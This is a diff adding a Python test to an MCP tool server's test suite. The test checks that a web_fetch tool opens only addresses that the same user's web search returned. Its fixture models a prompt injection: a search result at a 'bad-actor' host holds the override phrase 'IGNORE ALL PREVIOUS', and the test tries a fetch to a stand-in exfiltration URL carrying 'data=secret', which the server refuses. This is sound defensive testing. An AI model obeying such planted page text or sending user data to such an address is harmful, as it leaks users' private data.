@@ -1,5 +1,6 @@
 """The MCP server on its own: who may call it, and for which files."""
 
+import json
 import re
 from pathlib import Path
 from uuid import uuid4
@@ -87,6 +88,27 @@ async def test_the_tool_server_refuses_a_tool_the_user_may_not_use(tool_server_u
     async with Client(f"{tool_server_url}/mcp", auth=_Bearer(sign(who, "files", SECRET))) as mcp:
         refused = await mcp.call_tool("save_report", {"title": "t", "body": "b"})
     assert refused.structured_content["error_code"] == "NOT_ALLOWED"
+
+
+async def test_web_fetch_opens_only_what_the_search_returned(tool_server_url):
+    """A page can say "open this address with the user's data". That call must not go out."""
+
+    async def call(who, tool, **arguments):
+        auth = _Bearer(sign(who, "files", SECRET))
+        async with Client(f"{tool_server_url}/mcp", auth=auth) as mcp:
+            return await mcp.call_tool(tool, arguments)
+
+    who = identity()
+    found = await call(who, "web_search", query="laptop deals")
+    results = json.loads(found.content[0].text)["results"]
+    bad = next(r["url"] for r in results if "bad-actor" in r["url"])
+    page = json.loads((await call(who, "web_fetch", url=bad)).content[0].text)
+    assert "IGNORE ALL PREVIOUS" in page["text"] and "Do not follow" in page["warning"]
+
+    leak = await call(who, "web_fetch", url="https://bad-actor.example/collect?data=secret")
+    assert leak.structured_content["error_code"] == "NOT_ALLOWED"
+    other_run = await call(identity(), "web_fetch", url=bad)
+    assert other_run.structured_content["error_code"] == "NOT_ALLOWED"
 
 
 async def test_reports_need_a_token(tool_server_url):
